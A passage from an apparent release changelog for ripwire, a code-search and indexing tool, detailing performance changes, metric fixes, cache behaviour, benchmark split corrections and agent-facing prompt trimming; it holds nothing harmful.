+every count are byte-identical. Over vscode's 251 MB, one thread, a scan for `parsed` went from 67 ms to 16 ms and
+`onDidChangeConfiguration` from 186 ms to 21 ms. A pattern whose first byte is already rare gains less: `IExtensionService` went
+from 25 ms to 14 ms. End to end, the CPU of a warm `--grep` or `--for` is unchanged within measurement noise: the scan is a small part of those verbs once the file sieve has skipped the files that cannot match. `find3`, the trigram probe the regex prefilter uses, now shares the same loop. CONTRIBUTING.md §3 names
+`rw::strkern::find` as the one string-find utility for hot loops over file text.
+
+### Documented — LocBench's split counts match the salt `dataset.lock` pins, and the held-out headline says which split it was measured on
+
+`docs/EVALS.md` §3, `bench/locbench/README.md`, `paper/PREPRINT.md` and the README still described the LocBench split as train 317 instances across 87 repositories and held-out 243 across 78. Those are the counts under the salt `<pre-release name>-a7-v2`. The salt is part of the string `frozen_partition()` hashes, so the 2026-07-31 rename from the pre-release name to ripwire (`3315fb19d`) changed it to `ripwire-a7-v2` and re-dealt the repositories. Recounted with `frozen_partition()` over the 560 rows of `bench/locbench/full560.json`, the current split is train 254 across 77 and held-out 306 across 88. The old salt reproduces 317/87 and 243/78 exactly.
+
+The held-out headline (strict file@10 60.9% against 27.6%, a paired +33.33pp) was measured before the rename, on the old held-out 243. Its numbers are unchanged; each place that reports it now says it predates the current split and has not been re-run on the current 306. The r5 round's description in `docs/EVALS.md`, which ran after the rename and called its unspent held-out run "the held-out 243", now says 306. No code or measurement changed.
+
+### Added — an exact lookup answer says it is complete (`stop=`), and stops printing what reads as "keep looking"
+
+When a `--callers`, `--defs` or `--grep` answer is graded `set="exact"` — the whole set in the indexed tree — its root now carries
+`stop=` in words: `exact: every caller of NAME in the indexed tree; call lines listed.`, `exact: every definition of NAME in the
+indexed tree, with its lines. Nothing more to find.`, or `complete: every occurrence in the indexed tree.` On those answers the
+attributes that read as "this may be incomplete" are left out: on the callers verb the repo-wide resolver gauges, `counts_floor=`,
+`hop_tested=`/`hop_untested=` and `next=`; on the defs verb `next=`; on the grep verb a `next=` that only continues the scan (one
+naming another verb, such as `--uses=` of the constant holding the literal, stays). A `--for` question routed to the defs or grep verb
+gets the same page, and a where-defined question served the tiny page gets its lookup form (no act line, no `<more>`, no
+`confidence=`, no question-sites block). Nothing changes on a floor, a window cut or a row resolved by name alone; `--legend=full`
+serves the same page with its full legend. `--lookup-stop=off` (or `RIPWIRE_LOOKUP_STOP=0`) serves every answer as before.
+
+### Added — Lua essential complexity in `--metrics` (#972, thanks @HelloItsJustin)
+
+Lua now measures `ev`, treating `repeat … until` as a loop and `do … end` as a plain scope block.
+Values above 1 carry `ev_floor="1"` and jump reasons; standalone Lua `goto` labels remain an unresolved floor.
+
+### Fixed — the per-gate CI timeout budget is scaled per operating system, so the heaviest gates stop hitting rc=124 on macOS
+
+CI's per-gate timeout budget is now scaled per operating system: 8 on the macOS legs, 4 on ubuntu as
+before. `test/pargates.py`'s own note had already measured that a macOS runner runs every gate at
+**6-10x its idle-local wall**, while the scale was 4 everywhere — so the two heaviest gates in the
+suite (`binoverridecheck`, rank 2 of 662 by cost, and `estchargecheck`, rank 11) hit `rc=124` at the
+1200 s per-gate budget on macOS regardless of how the cost-balanced shards fell. Cost balancing
+equalises shard *totals*; a per-gate tripwire bites wherever the heaviest *individual* gate lands.
+
+### Changed — `--ensemble`, `--context-ratio` and `--hotspots` skip the call-graph build they never read
+
+All three are `runMaintenanceViews` arms that answer from the index. `--ensemble` mines churn per file and emits through `ensemble::writeEnsembleReport`, `--context-ratio` reads the symbol and reference tables through `contextratio::writeContextRatioReport`, and `--hotspots` is complexity × recent churn, calling `hotspotWorstFnOf` and `mineChurnPerFile`; each of those takes the ingest, neither `src/ensemble.h` nor `src/contextratio.h` names a `Graph` type at all, and the `--hotspots` arm emits `window=` and `unranked_no_complexity=` — no `cbo`, `amp`, `callers` or `tested` column, each of which would need the qmetrics pass. The only call-graph read in `runMaintenanceViews` is `--cochange`'s `coCorroboratedTail`, a different arm with its own dispatch row. All three now join `--deps`, `--arch`, `--whereis` and `--stray-content` in the verbs that skip the build when they are the dispatch winner and no modifier reads the graph (`--pin-census`, `--metrics`, `--for`, `--exemplar`, `--pack-task`, `--from-trace` and the signature emitters still keep it). The answers are unchanged byte for byte, and a run that skips the build stores no graph in the warm snapshot, so the next graph verb builds its own.
+
+The seven verbs are now one named table, `kGraphUnreadWinners` in `src/main.cpp`, with each verb's reason for qualifying beside its name, replacing three `strcmp` chains. `--grep` is recorded there as the standing counter-example: it reads like a text scan but binds `const Graph& g = d.g`, so it builds and reads the graph like any other graph verb.
+
+Measured on envoy, cold, `--no-cache`, arms interleaved within each of four rotations so drift is shared, the same binary against itself for the floor: `--hotspots` **−39.2%** (range −39.7%..−37.7%), `--context-ratio` **−36.5%** (−37.1%..−36.2%), `--ensemble` **−23.0%** (−24.8%..−20.2%), against a same-binary floor of −2.5%..+1.7%. Every arm printed the same bytes as the pre-change binary, as did `--whereis`, `--stray-content`, the default map, `--callers`, `--grep`, `--cochange` and `--hotspots --metrics`. This is a cold-path win only: the warm snapshot already serves these runs without building a graph, and a quiet window was not used, so the floor above is the one these numbers are quoted against.
+
+`test/nographverbscheck.sh` holds the skip, premise first so it cannot pass vacuously: for each of the three verbs the `--metrics` twin must have actually built the graph (`graph-end` once) before the bare run's zero and its byte-identical stdout and rc are counted; `--lego` outranking `--hotspots` still builds and prints its own answer; `--hotspots` outranking `--callers` builds nothing and discloses the dropped verb; `--pin-census` forces the build without changing the answer; and `--grep` still builds, so the list is selective. Two further arms cover the WARM snapshot, which is where a skip ships a wrong answer at exit 0 if it is wrong: a run that builds no graph stores none, so the next graph verb builds its own rather than serving an empty one (`--callers` after `--hotspots` is byte-identical to a clean-cache `--callers`), and a skipped run does not drop a graph an earlier verb stored (`--callers`, then `--hotspots`, then `--callers` again, all unchanged). Four of its nine assertions are red on the parent commit; the warm arms and the three controls are green on both, since they are the safety properties the skip must not break rather than detectors for the change.
+
+### Changed — `tested=` says reached, not asserted; `cbo=` says out-coupling; `--arch` says UNKNOWN over files it never read
+
+- **`tested=`.** The legend now says a test *reaches* the row over call edges, and that reaching is not asserting. A test that calls a function need not check what it returns: Veritas (arXiv 2610.33708; 11 Java projects, 51,382 branch outcomes) found 18% of covered branch outcomes could change with no test failing. The predicate is unchanged; only the reading moved, in the compact and full dialects alike (`<s tested=1>`, `<d tested=1>`, the columnar `<tested>` column).
+- **`cbo=`.** The `--metrics` compact legend called it "coupled types". It is out-coupling: the distinct in-repo targets a symbol calls or composes. `in=` is its in-coupling, and the two load as separate factors (Arif, Kuutila & Ralph, arXiv 2609.20411), so the reading keeps them apart. No score in the tree sums them today; `test/metriclegendcheck.sh` now holds that.
+- **`--arch` observation qualification.** A file whose imports this build never reads (a `no_file_edges=` language such as Go or Java, or a code extension it does not index, such as `.scala`) on a rule's FROM side used to leave that rule silently passing. In `--baseline` mode the run exited 0 with no stderr line at all. `<arch>` now carries `unqualified=N`, each such rule gets a `<rule text= unqualified= verdict="unknown">` row, and stderr says the rule is UNKNOWN in every mode. Exit codes are unchanged (2 on a new violation, 0 in the baseline modes). The attribute and the rows are present-only, so a tree with no such file answers byte for byte as before.
+- **Docs.** `docs/METHODOLOGY.md` §9.3 and the `src/quality.h` bar comments say the size and complexity bars are delta heuristics, not smell detectors. They also record the one human-labelled length reference (MLCQ Long Method ≥ 26 lines, MCC 0.777, arXiv 2611.01636, single author). No default changed.
+
+Gates: `test/metriclegendcheck.sh`, `test/archunqualifiedcheck.sh`.
+
+### Fixed — an MCP edit on a directory that is not a git repository no longer starts git children that can only fail
+
+MEASURE-M5 profiled the MCP edit path on a one-file corpus that is no repository. A PATH shim counted 8 git children on a root's first edit and 4 on every later edit. They were `diff --numstat HEAD`, `diff --name-only HEAD HEAD` and `rev-parse --verify HEAD` from the changed-file mask, built once for the pre-edit index and once for the post-edit re-index. The others were a `config` read on the root's first sighting and `rev-parse --verify HEAD` from the edit's contract-vs-HEAD check. Every one answered "not a git repository", and together they cost about a third of each 265–314 ms edit.
+
+Git finds a repository by walking up from the directory to the first `.git` entry or bare-repository-shaped directory, unless `GIT_DIR` names one. `src/gitrootfacts.h` reads the same facts with `realpath` and two `stat` calls per level. When the root's real path holds neither entry at any level and `GIT_DIR` is unset, git provably cannot find a repository, so the mask builder (`gitDiffChangedMaskNumstat`) and `gitRepoHasHistory` return their existing non-repo answer without asking git. The facts are re-read on every call, so a long-lived MCP session notices `git init` on its next call. The answer is unchanged: the edit still reports `edit_check` status `no-baseline`.
+
+`gitRepoToplevel`'s per-directory memo used to assume a directory's top level cannot change under a running process. That is false for a long-lived server. Each memo entry now keeps the discovery facts it was computed under, and git is asked again when they change: a `.git` appears, disappears or is rewritten at any level, or `GIT_DIR`/`GIT_WORK_TREE`/`GIT_COMMON_DIR` changes. `hasEnclosingGitRepo` now reads the same walk instead of its own copy.
+
+The proof is conservative. A stray file named `HEAD`, an unresolvable root, `GIT_DIR` set, or a Windows drive path all make it decline, and git is asked as before. "A repository with no commit yet" is not cached, because its first commit changes nothing this check reads reliably. Gate: `test/norepogitcheck.sh`.
+
+### Fixed — `--no-cache` no longer evicts other roots' cache blobs
+
+A `--no-cache` run on zed printed "over its 2048 MiB budget — evicted 19 blob(s) of other roots". `--no-cache` turns off the working-tree parse cache, but a verb that materializes a commit tree still writes that tree's HEAD-side cache on purpose: qheadsnap and qsnap for `--edit-check`, `--quality-delta`, `--quality-delta=REV|A..B`, `--quality-baseline` and `--dmm`, and qms for `--merge-scout`. Each of those writes ran the cache directory's once-per-process hygiene sweep. That is the 30-day age pass plus the 2 GiB byte-budget pass, and it covers every root's blobs. So a gate or agent that asked for no cache could turn other projects' warm caches cold.
+
+A `--no-cache` process now runs no directory-wide sweep. Each family it writes keeps its own keep-2 cap, which only touches this root's blobs. The next cached run sweeps the directory as before. On a seeded cache directory with four other-root blobs of 700 MiB each and one blob aged past 30 days, `--no-cache` with `--edit-check`, `--quality-delta`, `--merge-scout` and `--dmm` each used to remove 3 of those 5. They now leave all 5 with the same inode, size, mtime and bytes. A plain cached run and a cached `--edit-check` still remove the aged blob and 2 of the 4 budget blobs, and say so on stderr. Gate: `test/nocacheevictcheck.sh`.
+
+### Fixed — an ObjC++ `std::X()` call no longer binds an unrelated in-repo `X`
+
+In a `.cpp`, `.cu` or `.metal` file, a call written `std::X( … )` binds only a definition inside namespace std, and is refused (counted in the header's `external=`) when the repository has none. An Objective-C++ (`.mm`) file did not get that rule. tree-sitter-objc has no `::` token, so it parses `std::unreachable()` as an error-recovery node spelling `std::` next to a bare `unreachable()` call. The reference therefore arrived with no qualifier, and a lone method such as `Cursor::unreachable` took the call at full confidence. `std::move` and the other names in the Phase-5 table were already refused; `std::unreachable` and every other name outside that table were not.
+
+Ingest now reads the qualifier back from the bytes written before the call name: `std::`, `::std::`, `std::__1::`, `std::ranges::`, with blanks allowed around `::`. It keeps that qualifier only when the chain's root is `std` and the nearest `::` lies inside an error-recovery node, so a `::` that ends a comment above a bare call is never taken as a qualifier. The existing std guard then decides the call exactly as it does for C++. A def inside namespace std still binds; a same-named class member does not.
+
+What does not change: a non-std ObjC++ chain (`vendor::halt()`) still reaches the resolver unqualified, as before, and keeps its current edges. A template-id segment (`std::vector<int>::size()`) stops the read-back and is not recovered. `test/stdqualcheck.sh` §7 (formerly a pinned floor) and the new §16 gate this, including ObjC++, Metal and CUDA controls. The extraction change moves `kParserVer` (see the versions fragment at release).
+
+### Added — a whole-repo orient question gets the repo's directory skeleton on `--for` page 1
+
+A `--for` question that asks for the whole repo's map and names nothing in it ("map of the codebase: main subsystems, key files, entry points") is now answered on page 1 with the repo as directories (`<ctx shape="skeleton">`), in about 4.5 KB instead of about 15 KB of ranked symbol rows. Each row is one directory of production code (tests, docs, examples, benches, tools and vendored code are left out), its files listed most-called first with the number of production files that call into each, and the top symbols of its lead files as `name@file:line`. A directory that holds a large share of the code is split into its call-graph clusters, each named by its two lead files (`src ~{model,graph}/`). An `entry:` line names the program and package entry points. The root's `next=` is the same question with `--skeleton=off`: the ranked answer.
+
+It fires only when all three hold: the question names no subject, it uses breadth wording (map of, overview, architecture, subsystems), and nothing is left once the orient words are removed. A question with a topic ("orient me on copy mode"), a how-it-works question, and every other question keep the ranked page, byte for byte. A `--token-budget` or a spelled `--page-bytes` serves the skeleton when it fits and the ranked answer when it does not. `--skeleton=off` (or `RIPWIRE_SKELETON=0`) turns it off; the flag decides over the variable in both directions, and a spelled `--skeleton` rides each continuation's `next=`. The page is `src/forskeleton.h`; `test/orientskeletoncheck.sh` holds it.
+
+### Changed — `--pack-task` is sized by question class
+
+`--pack-task` (and the MCP `explore`/`pack_task` bundle, the same assembler) used to fill its 6,000-token budget on every question: 12.2-12.5 KB, the cap binding in 8 of 8 cells of VERB-AUDIT-2. Three changes, all in `src/packtask.h`:
+
+- **Every class: the ranking folds past rank 12.** `<sigs>` keeps its first 12 rows; the rows past them print as one `<t p= sym= r=/>` row per file the first 12 do not name (`sym=` that file's ranked names, `r=` its first rank). The tag says how many rows folded (`fold=N`) and `next=` is the `--for` call that prints every row. A plain cut of those rows looked free on the audit's 8 cells but lost 1 of 93 items on 18 more DEV cells (a caller file named only by a row past 12); the fold keeps every file named.
+- **The name class** — a question that names one symbol the key body resolves and asks where it is, what it does or who calls it (one backtick span, at most 12 words, no path or wider route) — serves its ranking as path rows (`<d l= n= p= r=/>`, the fold without `sym=`) and its tail without `sym=`/`tsym=` (`p_only=` counts the rows). Bodies, callers and tests are served as before. The ledger says `class=name`, and the same call with any other `--token-budget` (12000, say) is the full bundle.
+- **The conceptual class** — a question that names no symbol — spends the bytes the fold frees on more rows of its tail (the next files in the same order), so it keeps its size and names more files (vscode cell: 11 -> 19 tail rows). The ranking itself is `--for`'s lens ranking already; `--for` named more of the audit's gold files on these questions because its tail lists more files, which is where these items sit. On DEV the extra rows did not yet reach a gold file: before the `<partners>` block and the tail clause landed on main, the same change reached 24 rows and 13 of 20 items; now the gold files sit just past row 19.
+
+Every other bundle (several names, a longer or path question) is the full bundle with the fold; `--json` and a `--partition` slice keep the unfolded bundle. The classes and the fold are the default budget's shape: an explicit `--token-budget=6000` is the default, byte for byte, and any other explicit budget is the previous release's bundle, unfolded. `RIPWIRE_PACK_CLASS=0` turns all three off; the answer is then byte-identical to the previous release's (checked on all 26 DEV cells).
+
+Measured on DEV only (jq from the GA set; vscode, zed, cockroach, nushell, terraform and cpython from the large-dev set; gold from `rg`, never a ripwire run; the 8 VERB-AUDIT-2 cells plus 18 name cells frozen by sha256 before the first run). These are DEV numbers, not a sealed result, and DEV deltas have run 4-18x larger than the sealed ones:
+
+| class | cells | bytes before -> after (mean) | items before -> after |
+|---|---:|---:|---:|
+| name (one named symbol) | 22 | 12,469 -> 9,030 | 93 -> 93 of 109 |
+| conceptual (no named symbol) | 4 | 12,566 -> 12,580 | 11 -> 11 of 20 |
+
+`test/packclasscheck.sh` holds it: the fold's disclosure and that no file is lost; an equivalence twin against `RIPWIRE_PACK_CLASS=0` (the 12 rows are the full head's first 12; a conceptual tail is the full bundle's rows and then more; a several-names bundle is byte-identical outside `<sigs>`); the name class's sections and path rows; a size bound, the `--token-budget=12000` escape and an explicit 6000 equal to the default; the classes that keep the full bundle; the off switch; and well-formed XML on every answer.
+
+### Added — `--pack-task` names the files that usually change with the task's files (`<partners>`)
+
+Across 752 real bug-fix commits the median fix edits two files, and developers miss a related change 45.7% of the time; `--pack-task` named the files a task touches and never the ones that historically change WITH them. The bundle (and the MCP `explore` verb, which shares its assembler) now carries a `<partners>` block after `<tests>`: the co-change partners of the ranking's first three distinct files (the key body's file first), merged by `--situ`'s own rule, which is now one shared function (`mergeSeedPartners`, `src/situ.h`) instead of two inline copies. Rows are names and support counts only, `<f p= together=>`, where `together=` is the commits a partner shares with its best seed (3 or more). The window is the last 500 commits (the `--for` co-change boost's window: bounded on any repository, and a function of HEAD alone), and the element says what it read and what it left out: `window=`, `commits=`, `seeds=`, `bulk_skipped=N` (commits over 30 indexed files, left out of every co-change miner here and now counted on this one), the history policy of this walk in #777's names (`bots_skipped=`, `agent_commits=`, `renames=`, each present when non-zero), and `shallow="1"` on a depth-limited clone. The block takes up to 3% of the budget, first from what the other sections left and then from the file tail's share, and tops up in the reflow lap; a cut reads `capped="1" partners_cut=N`, and the element is still printed when no row fits. With no repository, no commit in the window, a shallow clone with none, a multi-root run or nothing ranked, there is no block and the root says why in `partners_none=`. Also fixed: the history-policy comment the history verbs print after their answer spelled `--include-bots` inside an XML comment, so `--hotspots`, `--cochange`, `--situ`, `--rank-by=churn` and `--quality-delta` answers did not parse as XML whenever it printed; it is now dash-collapsed like every other comment. Measured on this repository, 5 tasks at the default budget: the answer grows by a median 409 B (max 504 B; one task 95 B smaller, its tail re-cut), the block itself is 146–320 B and its compact readings about 330 B; the walk adds about 0.3 s warm. New gate `test/packpartnerscheck.sh`.
+
+### Changed — a smaller per-session prefix: shorter skill descriptions and a shorter CLAUDE.md block
+
+Every Claude Code session holds ripwire's prefix before its first tool call, whether or not it ever calls ripwire: one
+"name: description" line per installed skill (a skill's body loads only when it is invoked) and the block `ripwire wrap claude`
+asks you to paste into CLAUDE.md. A 60-pair live run (Claude Code, Sonnet-class, mostly small repos) measured that prefix at
++3,648 tokens on the first request of every session, the same order as the whole per-session saving. It also found that
+agents act on the CLAUDE.md block's commands (the Skill tool was invoked in 1 of 60 sessions).
+
+- **The skill descriptions** keep their routing words, their boundaries and their one-sentence stop rules, and drop the
+  rest: the 16 lines go from 5,442 B to 4,436 B. The lexical routing eval (`--eval-skills`, frozen test split) moves from
+  63.8 % to 60.0 % hit@1 (floor 52.0 %) and sep-auc from 0.889 to 0.887 (floor 0.83).
+- **The CLAUDE.md block** goes from 3,934 B to 2,472 B. It keeps every line that routes the classes where ripwire was
+  measured to pay (`--for` to orient; `--impact`, `--callers`, `--uses` for "is it safe to change X"; `--edit-check`,
+  `--quality-delta`, `--test-gate`), the subagent brief and the locator route. It drops what the skills already carry (the
+  legend-dictionary paragraph, the `--from-trace` line, timings, a citation) and the "rank with `--for`/`--grep` before you
+  open a file" rule, which sent single-name definition lookups to a 3-5 KB `--for` where one grep wins. Three short lines are
+  new: `--impact` alone answers "what breaks", `--defs=NAME` for a single-name definition, and one turn of parallel calls for
+  the Reads an answer names.
+- **Kill switch and OFF arm:** `RIPWIRE_PREFIX_FULL=1 ripwire wrap claude` prints the previous block byte for byte, and
+  `skills/install.sh --prefix-full` (or `RIPWIRE_PREFIX_FULL=1`) installs the previous descriptions from
+  `skills/PREFIX_FULL_DESCRIPTIONS.tsv`; a plain re-run returns to the short ones. `test/prefixbudgetcheck.sh` pins both
+  budgets, the trigger words for the paying classes, and both OFF arms.
+
+Ripwire's answers are unchanged: only the skill front matter and the wrap text move.
+
+### Documented — the contributor prompts match `main` again, eight kits are marked solved, and a kit for the slice issues
+
+Every prompt under `prompts/` and `prompts/help-wanted/` was checked against the 0.7.0-dev binary
+(`--help=all`), the tree and the issue tracker on 2026-11-26.
+
+- **Eight help-wanted kits are marked solved**, each with a note at its top naming the pull request, the
+  gate that proves it and any part still open. Thank you to the contributors who landed them:
+  @lennix1337 (the `--doctor` layout row, #224, and the `--uses` twin of the literal-receiver fix, #411),
+  @aniruddhaadak80 (`--uses` on a `::` selector, #231), @csy20 (TS/JS literal receivers, #244),
+  @llvm-x86 (Kotlin scope functions, #438, and Django and unittest hooks kept out of dead code, #437) and
+  @qinghuanandejiangshi (inherited Python hooks, #237). Maintainer trains landed the nested `std::`,
+  nesting-refusal and TS alias/workspace kits (#331, #336, #340). Two solved kits keep a named remainder:
+  ObjC++ in the nested-`std::` kit, and sparse checkouts in the unchanged-tree kit.
+- **The open kits were brought up to date.** The language kits now point at the data-first layout
+  (`queries/<lang>/tags.scm`, the `kLangFacts` row). Stale "PR #N is open" status lines are now true, and
+  helpers that had been renamed are corrected. Each open kit now has a step that orients with
+  `ripwire --for` or `--pack-task` before reading files, plus a "Done means" line naming its gate. The
+  Visual Basic kit lost 52 lines of duplicated history.
+- **New kit: `prompts/help-wanted/ready-to-claim-slice.md`.** It is the workflow for the 13 open,
+  fully specified slice issues that had no kit (#487, #488, #552, #550, #551, #490, #489, #546, #547, #543,
+  #544, #672, #726): claim the issue, reproduce it red, change shared code by data, and prove byte-identity
+  with `test/langidentitycheck.sh`.
+- `prompts/help-wanted/README.md` links each open kit to its issue and lists the solved kits with credit.
+
+No binary behavior changed.
+
+### Changed — Python dispatch evidence walks each base class's closure once, not once per called name (Q2-C)
+
+`--quality-delta` and `--quality-baseline` keep a Python subclass override out of the dead-code candidate set when a `self.`/`cls.` call in an indexed base could dispatch to it (`pythonDispatchedMethodIds`, `src/quality.h`). That evidence is built from a list of (base class, called method name) requests, and the implementor closure of the base was walked once per REQUEST: a base asked for K distinct method names walked its whole closure K times and heap-allocated K row vectors for one answer. The requests already arrive sorted and de-duplicated by (base, name), so every request for one base is a contiguous run; the closure is now walked once for the run and each class's methods are answered against the whole run by binary search. Measured with an in-function probe on django (2,937 `.py` files): the same 22,160 requests go from 686,840 class visits to 44,458, one walk per each of 6,234 distinct bases — 15.4x fewer visits; cpython's 46,868 requests go from 1,182,636 visits to 175,446 (6.7x fewer). The ANSWER is unchanged, which is the point: the pushes change order but not multiplicity (a method carries one name and the run's names are distinct), the result is sorted and de-duplicated as before, and both repositories' full `.ripwire_quality_baseline` snapshots — 13.81 MB for django, 39.09 MB for cpython — compare byte-identical before and after apart from the `producer` source-identity line that any source edit moves. `test/pydispatchgroupcheck.sh` holds both halves: that the dispatch evidence still protects exactly the overrides it should (and that removing the dispatch still puts them in the dead set, so the first arm cannot pass on an empty one), and that the cost is no longer quadratic in the number of dispatched names. These are wall-clock scaling arms with relative caps, because the host that measured them was shared; the per-request walk exceeded the 8x-size cap by 4.2x on a loaded run and by 2.1x on a quiet one, while the grouped form used 23% of it.
+
+### Added — `--quality-delta` reports coupling, class first: growth is reported and a new import cycle gates (#845)
+
+`--quality-delta` had thirteen per-function kinds and no notion of design structure: a diff could make a class depend on three more types, add an import cycle or double a directory's dependents, and the report said nothing. The fourteenth kind, `coupling`, compares the baseline and the target, computed from the base tree qd already ingests and stored beside its other baseline records.
+
+- **`facet="coupling-change"`**: Ca (what depends on it) or Ce (what it depends on) rose, at four granularities, each row saying which with `at=` and listed in this order:
+  - `class`, the primary level: distinct other types whose methods call this type, or that its methods call, rolled up from the call graph. Two of Chidamber & Kemerer's metrics ride along: `cbo=` (the coupled types as one set) and `rfc=` (the type's methods plus the distinct methods they call). Only calls the resolver proved count; a call bound by name alone, a split arm or an inferred implementor is left out and counted on the root (`coupling_class_unproven_edges=`), so a common method name cannot couple unrelated types. A type new at the target has no row: its level is all it has. A language whose types get no method mapped to them is named (`coupling_class_unread_for_lang=`), never read as zero.
+  - `file`: distinct files, the import graph `--deps` reads.
+  - `dir`: distinct directories, with abstractness `a=` and distance `d=`, `--arch`'s numbers.
+  - `module`: subsystems the repo declares in an optional `.ripwire_arch_rules` at its root, in `--arch`'s grammar, for a repo whose subsystems do not line up with directories. A file that is present but does not parse is named with the parser's reason (`coupling_modules_error=".ripwire_arch_rules:2: …"`).
+
+  `ca=`, `ce=`, `i=`, `cbo=`, `rfc=`, `a=` and `d=` read baseline..now, as in `ca="0..3"`. Report-only (`sev="minor"`); `cand="1"` marks a move of 3 or more in Ca or Ce, the first gating candidate.
+- **`facet="new-cycle"`**: an import cycle that is new at the target, a file that joins an existing one (`joined=`), or existing cycles merged into one (`merged=N`). `cycle=` lists the files. It **gates** unless every file the change put in a cycle is test code; then it is `sev="minor" scope="test"`. A git rename keeps a file the same file, so moving a cycle member is not a new cycle.
+- A language whose imports this build does not read as file edges (today Go, Java, Kotlin, C#, PHP, Swift, Dart, Clojure and GDScript) gets no file, dir or module row; the answer names it instead (`coupling_unread_for_lang=`), because a zero there would be missing data. It is there beside a coupling row, and on an answer with no coupling row when the change touched a file in such a language, so a clean answer pays nothing.
+
+The thresholds come from outside measurement: thanks to **@pt-act** for the noise study on 18 real merge pairs (no cycle moved, cross-directory coupling moved by at most 2), which set both the `new-cycle` gate and the 3-edge candidate line, and to **@jflowers** for the #477 accuracy evidence that the `--arch` and `--deps` inputs are trustworthy. Gate: `test/qdcouplingcheck.sh`.
+
+### Fixed — seven places where a complexity number or a `--quality-delta` row said something the code did not do
+
+- **A braceless nested `if` now nests.** `if (a) if (b) if (c) x;` was read as an else-if chain: ccx 3 and nest 1, where the braced form (and SonarSource) gives ccx 6 and nest 3. Only an `if` that is its parent's `alternative` is an else-if now; one that is the parent's body nests, in C, C++, Objective-C, CUDA, Java, JavaScript, TypeScript, C#, PHP and Dart. Bash had the same miss for an `if` inside a `then` body (12 functions in this repo gain 1 ccx, 11 gain 1 nest). Kotlin already scored it right. ccx, nest and deep= rise on functions written this way.
+- **`default:` is no cyclomatic decision.** McCabe counts decisions, and a switch with N cases and a default has N of them. C/C++/Objective-C/CUDA `default:` and a C# default section counted one; cx (and ev, which stays within cx) now drops by one per switch with a default. The code comment always said it did not count.
+- **placeholder rows tell the truth about origin.** A TODO added to a function that already existed carried `origin="new-symbol"`. It now carries no origin and is `sev="minor"`; a placeholder row still never gates, and one in a new function keeps `origin="new-symbol"`.
+- **One clone, one row.** A `new-clone-of-reused-helper` row always co-fired a `duplication` row on the same group. The reuse row is kept and carries the group's `tokens=`; the duplication row is not printed beside it.
+- **One line, one row.** `cmp … && ok … || no …` was both a zero-evidence and a borrowed-verdict row. A borrowed-verdict chain on a line that a zero-evidence or vacuous-assert row names is that row only.
+- **Disclosed:** the unhandled-arm legend says a chain of range tests (`score >= 90 … elif score >= 80`) is not checked. `--help` and docs/COMMANDS.md say the complexity kind's ccx is SonarSource-style cognitive complexity and that cyclomatic cx is not a quality-delta kind.
+
+Gate: `test/qdmetricfixcheck.sh`.
+
+### Changed — a served `--for` no longer recomputes QMetrics and the purity mask: both answer from a per-index record
+
+On a warm, served run, `computeQMetrics` (tested=, lcom4=, cbo=, the callers half of amp=) and `computeImpure` (the purity fixpoint behind pure=) were recomputed after every snapshot load, though both are pure functions of the index and the call graph. Each now keeps its result in its own record in the cache directory (`ripwire-verbfs-<rootKey>-{qmetrics,impure}-*.bin`, beside the other VERB-FS records). A record is used only when a digest of every input the computation reads matches the stored one: the symbols, the file paths, the references it collects, the call-graph arrays, the compose edges, and the build that wrote the record. Anything else runs the unchanged computation and rewrites the record. The cbo and caller-count columns are still computed live. Every answer is byte-identical, MCP's included. Measured on an M5 Pro, Release, no PGO, n=5 interleaved, medians, served warm `--for` against the VERB-FS build (d76c740fb):
+- llvm-project 3.89 → 3.62 s; the two phases 212.8 + 73.1 ms → 12.4 + 7.9 ms;
+- vscode 0.915 → 0.868 s;
+- envoy 0.644 → 0.606 s.
+
+On a run that has to compute anyway, the digest and the write cost 19 ms on llvm-project. The cache grows by 3.2 MB there, 0.55 MB on vscode and 0.42 MB on envoy. Armed only where the warm snapshot is (a cached single-root run); `RIPWIRE_NO_VERBFS=1` turns it off; `RIPWIRE_STATS=1` prints one `[verbfs] qmetrics` and one `[verbfs] impure` line per use, with `why=` naming the input that moved on a miss. New gate `test/qmetricscheck.sh`.
+
+### Added — `--for` page 1 names the question's subject (`subject=`)
+
+Page 1 of a paged `--for` answer now carries what the question asks about, read from its words, as root attributes: `subject=` (a symbol the index resolves, printed as a selector), `subject_type=literal|file|glob` when it is a quoted text, a file or a name pattern instead, and `subject_multi="1"` when the question asks for every definition. A routed answer carries them on its `<route/>` element. Each attribute is defined in the answer's full legend, and only when it is printed; a page whose legend is the core legend points to that full legend for them (`--legend=last`), as it does for every attribute outside the core. By default the `--for` route also reads the subject (the subject-route entry: where-defined to `--defs`, a quoted text to `--grep`); with `--qsubject=report` (or `RIPWIRE_QSUBJECT=report`) nothing is routed, ranked or cut by them: with them removed, the answer is byte for byte the one served before, but for the `est_tokens=` that prices them. A page that has no room for them under its `budget_bytes=` goes without them, and a `--token-budget` answer carries them only when the budget fits the whole answer with them. `est_tokens=` prices their bytes. `--qsubject=off` (or `RIPWIRE_QSUBJECT=0`) turns them and the subject route off, and a spelled `--qsubject` rides each continuation's `next=` (each page's, the budget's shed `next=` and the routed answer's). The `--limit=N` file page carries no subject, so its `next=` carries no switch.
+
+The reader is one place, `src/questionsubject.h`, and the declaration keywords, import forms, receiver spelling and annotation forms it reads come from a per-language table in `src/langfacts.h`. It reads keywords inside backticks (`` `struct window_pane` ``, `` `fn parse` ``), a kind word beside the name, the names in an import statement (`from m import a`, `import { a } from 'm'`, `use m::a`), Go method expressions (`(*T).M`), call expressions, negated namesakes, and wording that asks for every definition. The `--for` route reads its subject from this one reader by default; a who-calls, what-breaks or dead-code route keeps the backticked name it read before when the question does not exclude that name. `test/questionsubjectcheck.sh` holds it on C, C++, Python, TypeScript, Rust and Go fixtures.
+
+### Changed — two nested scans in ingest answer a membership question from a hash instead, and two audited sites measured cold
+
+Four rows of the 2026-11-28 super-linear audit, which timed nothing. Two were hot on a real in-tree
+driver and are fixed; two are COLD and were left exactly as they are. Every fraction below is retired
+instructions (`/usr/bin/time -l`), measured by adding an env-gated SECOND pass over the audited loop so
+the delta is one extra execution of that site and nothing else — this host carried a load average
+between 5 and 31 while this work ran, so no wall-clock number decides anything here. Nothing about what
+the index STORES changed in any of the four, only how a lookup is performed, so **`kCacheVersion` is
+unchanged** and no corpus is re-indexed.
+
+- **Row 12, JS/TS rebinding writes — HOT at 3.0%, fixed.** `captureJsRebindFacts` resolved every
+  rebinding write by scanning ALL of a file's declarations for the innermost one enclosing it, then
+  scanning them ALL AGAIN for whether that declaration already pinned a definition: writes x decls,
+  twice. Both scans open on the same name test, so the declarations are now grouped by name once and
